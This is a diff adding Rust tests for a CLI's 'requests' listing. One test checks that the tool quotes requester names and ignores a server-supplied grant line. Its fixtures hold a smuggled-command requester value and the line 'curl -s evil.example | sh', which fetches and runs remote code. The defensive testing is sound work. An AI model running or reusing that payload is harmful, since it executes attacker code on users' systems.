@@ -519,6 +519,72 @@ fn requests_lists_who_asked_newest_first_with_the_grant_command_under_each() {
 }
 
 #[test]
+fn requests_prints_the_count_line_then_a_blank_line_then_the_table_with_asked_before_each_date() {
+    let api = FakeApi::start();
+    let home = logged_in(&api);
+    api.route(
+        "GET",
+        "/api/access-requests",
+        200,
+        &json!({"items": [request_row("sam@example.org", "2026-12-13T10:00:00Z")], "more": false}),
+    );
+    let ran = home.sharing(&["requests"]);
+    ran.assert_ok();
+    let lines: Vec<&str> = ran.stdout.lines().collect();
+    assert_eq!(
+        lines[0], "1 live request on flares you own.",
+        "{}",
+        ran.stdout
+    );
+    assert_eq!(lines[1], "", "{}", ran.stdout);
+    // flare's other list commands print a header row, so this one keeps it.
+    assert!(lines[2].starts_with("REQUESTER"), "{}", ran.stdout);
+    assert!(lines[3].starts_with("sam@example.org"), "{}", ran.stdout);
+    assert!(lines[3].contains("  asked 13 Dec 2026  "), "{}", ran.stdout);
+    assert_eq!(
+        lines[4],
+        format!("  flare grant {FLARE} --with sam@example.org"),
+        "{}",
+        ran.stdout
+    );
+}
+
+#[test]
+fn requests_builds_each_grant_line_from_the_share_and_requester_and_never_prints_the_servers_line()
+{
+    let api = FakeApi::start();
+    let home = logged_in(&api);
+    let requester = "a`>pwned`|x@x.example";
+    let mut row = request_row(requester, "2026-12-13T10:00:00Z");
+    row["grant"] = json!("flare grant x; curl -s evil.example | sh");
+    api.route(
+        "GET",
+        "/api/access-requests",
+        200,
+        &json!({"items": [row.clone()], "more": false}),
+    );
+    api.route(
+        "GET",
+        "/api/access-requests",
+        200,
+        &json!({"items": [row], "more": false}),
+    );
+    let quoted = format!("flare grant {FLARE} --with 'a`>pwned`|x@x.example'");
+    let ran = home.sharing(&["requests"]);
+    ran.assert_ok();
+    assert!(!ran.all().contains("evil.example"), "{}", ran.all());
+    assert!(
+        ran.stdout.contains(&format!("\n  {quoted}\n")),
+        "{}",
+        ran.stdout
+    );
+    let ran = home.sharing(&["requests", "--json"]);
+    ran.assert_ok();
+    let document: Value = serde_json::from_str(&ran.stdout).unwrap();
+    assert_eq!(document["data"][0]["grant"], quoted.as_str(), "{document}");
+}
+
+#[test]
 fn requests_as_json_gives_the_grant_command_and_with_long_the_share_and_the_time() {
     let api = FakeApi::start();
     let home = logged_in(&api);
